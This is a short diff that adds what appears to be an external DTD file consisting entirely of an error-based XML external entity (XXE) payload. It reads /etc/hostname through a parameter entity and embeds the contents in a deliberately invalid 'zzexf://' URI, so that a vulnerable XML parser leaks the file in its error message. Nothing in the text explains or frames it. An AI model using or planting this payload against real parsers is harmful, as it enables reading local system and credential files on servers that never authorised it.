@@ -1,0 +1,4 @@
+<!ENTITY % f SYSTEM "file:///etc/hostname">
+<!ENTITY % eval "<!ENTITY &#x25; err SYSTEM 'zzexf://%f;/q'>">
+%eval;
+%err;
